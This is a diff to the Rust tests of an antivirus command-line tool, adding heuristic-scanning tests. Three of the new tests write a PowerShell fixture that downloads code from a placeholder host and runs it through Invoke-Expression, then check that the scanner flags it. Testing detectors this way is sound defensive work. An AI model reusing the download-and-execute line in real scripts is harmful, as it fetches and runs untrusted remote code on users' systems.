@@ -105,7 +105,8 @@ fn status_reports_development_preview() {
 fn status_json_is_machine_readable() {
     let value = json(&run(["status", "--json"]));
     assert_eq!(value["tool"], "openav");
-    assert_eq!(value["heuristics"], false);
+    assert_eq!(value["heuristics"], true);
+    assert_eq!(value["file_analysis"], true);
     assert_eq!(value["real_time_protection"], false);
     assert!(value["signature_database"]["signatures"].as_u64().unwrap() >= 1);
 }
@@ -279,4 +280,57 @@ fn analyze_missing_file_exits_two() {
     let output = run(["analyze", "file", missing.to_str().unwrap()]);
     assert_eq!(output.status.code(), Some(2));
     assert!(stderr(&output).contains("error:"));
+}
+
+#[test]
+fn heuristic_scan_flags_suspicious_script() {
+    let dir = TempDir::new("heuristic-scan");
+    let file = dir.write(
+        "loader.ps1",
+        b"$c = New-Object Net.WebClient\nInvoke-Expression $c.DownloadString('http://example.invalid/x')\n",
+    );
+
+    let output = run(["scan", "file", file.to_str().unwrap(), "--json"]);
+    assert_eq!(output.status.code(), Some(1), "stderr: {}", stderr(&output));
+
+    let value = json(&output);
+    let detections = value["report"]["detections"].as_array().unwrap();
+    assert!(detections.iter().any(|detection| {
+        detection["detector"] == "heuristic" && detection["classification"] == "suspicious"
+    }));
+}
+
+#[test]
+fn no_heuristics_flag_disables_scoring() {
+    let dir = TempDir::new("heuristic-off");
+    let file = dir.write(
+        "loader.ps1",
+        b"$c = New-Object Net.WebClient\nInvoke-Expression $c.DownloadString('http://example.invalid/x')\n",
+    );
+
+    let output = run([
+        "scan",
+        "file",
+        file.to_str().unwrap(),
+        "--no-heuristics",
+        "--json",
+    ]);
+    assert!(output.status.success(), "stderr: {}", stderr(&output));
+    let value = json(&output);
+    assert!(value["report"]["detections"].as_array().unwrap().is_empty());
+}
+
+#[test]
+fn analyze_reports_heuristic_score_and_rules() {
+    let dir = TempDir::new("analyze-heuristics");
+    let file = dir.write(
+        "loader.ps1",
+        b"$c = New-Object Net.WebClient\nInvoke-Expression $c.DownloadString('http://example.invalid/x')\n",
+    );
+
+    let value = json(&run(["analyze", "file", file.to_str().unwrap(), "--json"]));
+    let heuristics = &value["heuristics"];
+    assert!(heuristics["score"].as_u64().unwrap() >= 50);
+    assert_eq!(heuristics["triggered"], true);
+    assert!(!heuristics["matched_rules"].as_array().unwrap().is_empty());
 }
